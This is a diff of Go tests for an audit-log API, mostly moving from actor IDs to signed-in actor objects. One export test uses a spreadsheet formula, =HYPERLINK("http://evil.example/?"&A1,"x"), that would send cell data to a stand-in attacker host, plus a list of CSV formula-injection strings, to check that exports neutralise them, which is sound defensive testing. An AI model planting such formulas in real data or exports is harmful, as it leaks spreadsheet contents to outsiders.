@@ -22,13 +22,15 @@ import (
 	"time"
 
 	"github.com/ohmyrasp/control-plane/internal/control"
+	"github.com/ohmyrasp/control-plane/internal/control/storetest"
+	"github.com/ohmyrasp/control-plane/internal/tenancy"
 )
 
-// record writes n entries of one action by actor, each under its own resource.
-func recordAudit(t *testing.T, store control.Store, actorID string, action string, resources ...string) {
+// recordAudit writes one entry of action by actor under each resource.
+func recordAudit(t *testing.T, store control.Store, actor storetest.Actor, action string, resources ...string) {
 	t.Helper()
 	for _, resource := range resources {
-		if err := store.RecordAuditLog(t.Context(), actorID, action, resource, map[string]any{"note": "kept " + resource}); err != nil {
+		if err := store.RecordAuditLog(actor.In(t.Context()), action, resource, map[string]any{"note": "kept " + resource}); err != nil {
 			t.Fatal(err)
 		}
 	}
@@ -41,17 +43,18 @@ func TestAuditLogsListWithFiltersPagesAndActors(t *testing.T) {
 	store := testStore(t, func() time.Time { return now })
 	client := newTestClientWithServer(t, NewServer(store, slog.New(slog.NewTextHandler(io.Discard, nil))))
 	token := client.login(t)
-	ada, _ := client.createUser(t, "ada@example.test", []control.Role{control.RoleViewer}, []string{"app_default"})
+	ada, _ := client.createUser(t, "ada@example.test", []control.Role{control.RoleViewer}, tenancy.Only("app_default"))
 	// Entry pol_N is recorded at minute N.
-	record := func(minute int, actorID string, action string) {
+	adaActor := storetest.SignIn(t, store, "ada@example.test", testUserPassword)
+	record := func(minute int, actor storetest.Actor, action string) {
 		now = time.Date(2026, 5, 31, 0, minute, 0, 0, time.UTC)
-		recordAudit(t, store, actorID, action, fmt.Sprintf("pol_%d", minute))
+		recordAudit(t, store, actor, action, fmt.Sprintf("pol_%d", minute))
 	}
-	record(1, ada.ID, "policy.assign")
-	record(2, ada.ID, "policy.assign")
-	record(3, ada.ID, "policy.assign")
-	record(4, testAdminID, "policy.assign")
-	record(5, testAdminID, "user.update")
+	record(1, adaActor, "policy.assign")
+	record(2, adaActor, "policy.assign")
+	record(3, adaActor, "policy.assign")
+	record(4, client.adminActor(t), "policy.assign")
+	record(5, client.adminActor(t), "user.update")
 
 	page := client.request(t, http.MethodGet, "/api/v1/audit-logs?action=policy.assign&limit=3", token, nil)
 	items := arrayValue(t, page, "items")
@@ -105,7 +108,7 @@ func TestAuditLogsListWithFiltersPagesAndActors(t *testing.T) {
 func TestAuditLogsRefuseWhatTheContractDoesNotAllow(t *testing.T) {
 	client := newTestClient(t)
 	token := client.login(t)
-	recordAudit(t, client.store, testAdminID, "cursor.test", "one", "two")
+	recordAudit(t, client.store, client.adminActor(t), "cursor.test", "one", "two")
 	other := client.request(t, http.MethodGet, "/api/v1/audit-logs?limit=1", token, nil)
 	cursor := stringValue(t, other, "next_cursor")
 	for name, tc := range map[string]struct {
@@ -138,7 +141,7 @@ func TestAuditLogsRefuseWhatTheContractDoesNotAllow(t *testing.T) {
 func TestAuditCursorsContinueOnlyTheListTheyCameFrom(t *testing.T) {
 	client := newTestClient(t)
 	token := client.login(t)
-	recordAudit(t, client.store, testAdminID, "cursor.test", "one", "two", "three")
+	recordAudit(t, client.store, client.adminActor(t), "cursor.test", "one", "two", "three")
 	base := map[string]string{
 		"actor_id": testAdminID,
 		"action":   "cursor.test",
@@ -207,7 +210,7 @@ func assertCursorRefused(t *testing.T, rec *httptest.ResponseRecorder, what stri
 func TestAuditBoundsAtTheEdgesOfTimeAreStillBounds(t *testing.T) {
 	client := newTestClient(t)
 	token := client.login(t)
-	recordAudit(t, client.store, testAdminID, "bounds.test", "one")
+	recordAudit(t, client.store, client.adminActor(t), "bounds.test", "one")
 	count := func(query string) int {
 		t.Helper()
 		return len(arrayValue(t, client.request(t, http.MethodGet, "/api/v1/audit-logs?action=bounds.test&"+query, token, nil), "items"))
@@ -236,8 +239,8 @@ func TestAuditLogsAreForAdministratorsOnly(t *testing.T) {
 	client := newTestClient(t)
 	admin := client.login(t)
 	entry := arrayValue(t, client.request(t, http.MethodGet, "/api/v1/audit-logs?limit=1", admin, nil), "items")[0].(map[string]any)["id"].(string)
-	_, viewer := client.createUser(t, "viewer@example.test", []control.Role{control.RoleViewer}, nil)
-	_, engineer := client.createUser(t, "engineer@example.test", []control.Role{control.RoleSecurityEngineer}, []string{"app_default"})
+	_, viewer := client.createUser(t, "viewer@example.test", []control.Role{control.RoleViewer}, tenancy.All())
+	_, engineer := client.createUser(t, "engineer@example.test", []control.Role{control.RoleSecurityEngineer}, tenancy.Only("app_default"))
 	for _, path := range []string{"/api/v1/audit-logs", "/api/v1/audit-logs/" + entry, "/api/v1/audit-logs/export"} {
 		for name, token := range map[string]string{"viewer": viewer, "security engineer": engineer} {
 			assertErrorBody(t, client.raw(t, http.MethodGet, path, token, nil, nil), http.StatusForbidden, map[string]any{"error": "forbidden", "message": "You do not have permission to do this."})
@@ -252,9 +255,9 @@ func TestAuditLogsAreForAdministratorsOnly(t *testing.T) {
 func TestAuditLogEntryOpensById(t *testing.T) {
 	client := newTestClient(t)
 	token := client.login(t)
-	recordAudit(t, client.store, testAdminID, "policy.assign", "pol_old")
+	recordAudit(t, client.store, client.adminActor(t), "policy.assign", "pol_old")
 	for i := range 3 {
-		recordAudit(t, client.store, testAdminID, "user.update", fmt.Sprintf("usr_%d", i))
+		recordAudit(t, client.store, client.adminActor(t), "user.update", fmt.Sprintf("usr_%d", i))
 	}
 	all := arrayValue(t, client.request(t, http.MethodGet, "/api/v1/audit-logs?resource=pol_old", token, nil), "items")
 	listed := all[0].(map[string]any)
@@ -286,29 +289,30 @@ func readCSV(t *testing.T, rec *httptest.ResponseRecorder) [][]string {
 func TestAuditExportKeepsSpreadsheetsFromRunningFormulas(t *testing.T) {
 	client := newTestClient(t)
 	token := client.login(t)
-	attacker, err := client.store.CreateUser(t.Context(), client.adminActor(t), control.NewUser{
+	attacker, err := client.store.CreateUser(client.adminActor(t).In(t.Context()), control.NewUser{
 		Email: "attacker@example.test", Name: `=HYPERLINK("http://evil.example/?"&A1,"x")`, Password: testUserPassword,
 		Roles: []control.Role{control.RoleViewer}, Access: control.UserAccess{Mode: control.AccessAll},
 	})
+
 	if err != nil {
 		t.Fatal(err)
 	}
-	for _, resource := range []string{"=1+1", "+1", "-1", "@SUM(A1)", "\t=1", "\r=1", " =1+1", "  @SUM(A1)", "\n=1+1", "plain", "a=b"} {
-		recordAudit(t, client.store, attacker.ID, "formula.test", resource)
-	}
+	recordAudit(t, client.store, storetest.SignIn(t, client.store, attacker.Email, testUserPassword), "formula.test",
+		"=1+1", "+1", "-1", "@SUM(A1)", "\t=1", "\r=1", " =1+1", "  @SUM(A1)", "\n=1+1", "plain", "a=b")
 	// An address can start with a marker too.
-	mailer, err := client.store.CreateUser(t.Context(), client.adminActor(t), control.NewUser{
+	mailer, err := client.store.CreateUser(client.adminActor(t).In(t.Context()), control.NewUser{
 		Email: "+1-evil@example.test", Name: "Mailer", Password: testUserPassword,
 		Roles: []control.Role{control.RoleViewer}, Access: control.UserAccess{Mode: control.AccessAll},
 	})
+
 	if err != nil {
 		t.Fatal(err)
 	}
-	recordAudit(t, client.store, mailer.ID, "formula.test", "by-mailer")
-	if rows := readCSV(t, client.raw(t, http.MethodGet, "/api/v1/audit-logs/export?actor_id="+mailer.ID, token, nil, nil)); len(rows) != 2 || rows[1][5] != "'+1-evil@example.test" {
+	recordAudit(t, client.store, storetest.SignIn(t, client.store, mailer.Email, testUserPassword), "formula.test", "by-mailer")
+	if rows := readCSV(t, client.raw(t, http.MethodGet, "/api/v1/audit-logs/export?action=formula.test&actor_id="+mailer.ID, token, nil, nil)); len(rows) != 2 || rows[1][5] != "'+1-evil@example.test" {
 		t.Fatalf("expected the actor's email to be text, got %q", rows)
 	}
-	rec := client.raw(t, http.MethodGet, "/api/v1/audit-logs/export?actor_id="+attacker.ID, token, nil, nil)
+	rec := client.raw(t, http.MethodGet, "/api/v1/audit-logs/export?action=formula.test&actor_id="+attacker.ID, token, nil, nil)
 	rows := readCSV(t, rec)
 	if got, want := rows[0], []string{"id", "created_at", "actor_kind", "actor_id", "actor_name", "actor_email", "action", "resource", "details"}; !slices.Equal(got, want) {
 		t.Fatalf("expected the header %v, got %v", want, got)
@@ -387,13 +391,13 @@ func TestAuditExportStopsAtTenThousandAndSaysSo(t *testing.T) {
 	client := newTestClientWithServer(t, NewServer(store, slog.New(slog.NewTextHandler(io.Discard, nil))))
 	token := client.login(t)
 	for i := range contractCap {
-		recordAudit(t, client.store, testAdminID, "bulk.test", fmt.Sprintf("bulk-%05d", i))
+		recordAudit(t, client.store, client.adminActor(t), "bulk.test", fmt.Sprintf("bulk-%05d", i))
 	}
 	exact := client.raw(t, http.MethodGet, "/api/v1/audit-logs/export?action=bulk.test", token, nil, nil)
 	if rows := readCSV(t, exact); len(rows) != contractCap+1 || exact.Header().Get("X-Truncated") != "false" {
 		t.Fatalf("expected exactly the cap, whole, got %d rows truncated %q", len(rows)-1, exact.Header().Get("X-Truncated"))
 	}
-	recordAudit(t, client.store, testAdminID, "bulk.test", "bulk-extra")
+	recordAudit(t, client.store, client.adminActor(t), "bulk.test", "bulk-extra")
 	over := client.raw(t, http.MethodGet, "/api/v1/audit-logs/export?action=bulk.test", token, nil, nil)
 	rows := readCSV(t, over)
 	if len(rows) != contractCap+1 || over.Header().Get("X-Truncated") != "true" {
